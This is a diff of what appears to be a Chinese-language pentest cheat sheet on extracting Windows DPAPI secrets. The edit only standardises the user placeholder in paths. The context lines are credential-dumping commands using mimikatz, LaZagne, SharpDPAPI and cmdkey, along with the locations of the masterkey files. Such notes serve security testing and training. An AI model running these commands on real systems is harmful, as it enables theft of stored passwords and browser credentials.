@@ -1199,7 +1199,7 @@ mimikatz.exe "privilege::debug" "sekurlsa::dpapi" exit
 
 # 方法2：从文件系统提取
 # Masterkey文件位置:
-# 用户: C:\Users\<user>\AppData\Roaming\Microsoft\Protect\<SID>\
+# 用户: C:\Users\<USER>\AppData\Roaming\Microsoft\Protect\<SID>\
 # 系统: C:\Windows\System32\Microsoft\Protect\S-1-5-18\User\
 
 # 解密Masterkey（需要用户密码或SHA1哈希）
@@ -1261,7 +1261,7 @@ laZagne.exe browsers -firefox
 # 或凭据管理器: cmdkey /list
 
 # 使用mimikatz提取
-mimikatz.exe "dpapi::cred /in:C:\Users\user\AppData\Local\Microsoft\Credentials\CREDENTIAL_FILE" exit
+mimikatz.exe "dpapi::cred /in:C:\Users\<USER>\AppData\Local\Microsoft\Credentials\CREDENTIAL_FILE" exit
 
 # 使用SharpDPAPI
 SharpDPAPI.exe credentials
